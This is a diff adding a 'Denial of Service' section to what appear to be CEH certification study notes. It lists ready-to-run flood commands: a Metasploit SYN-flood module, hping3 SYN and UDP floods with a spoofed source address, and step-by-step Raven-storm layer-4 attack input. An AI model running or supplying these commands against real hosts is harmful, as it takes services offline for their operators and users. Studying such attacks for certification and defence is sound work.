@@ -928,4 +928,37 @@ https://phishtank.org/
 
 # Denial of Service
 
+**SYN FLOOD**
+
+**Metasploit:**
+
+`auxiliary/dos/tcp/synflood`
+
+
+**hping3**
+
+`hping3 -S (Target IP Address) -a (Spoofable IP Address) -p (PORT) --flood` [TCP MODE]
+
+`hping3 -2 -p (PORT) --flood (Target IP Address)` [UDP MODE]
+
+
+**Raven-storm**
+
+`rst`
+
+![image](https://github.com/Dlopez86/CEH/assets/145257362/535cd14f-18b5-44b8-aee2-5a980ee64974)
+
+`l4`
+
+`ip [Target]`
+
+`port [port]`
+
+`threads [N]`
+
+`run`
+
+
+
+
 
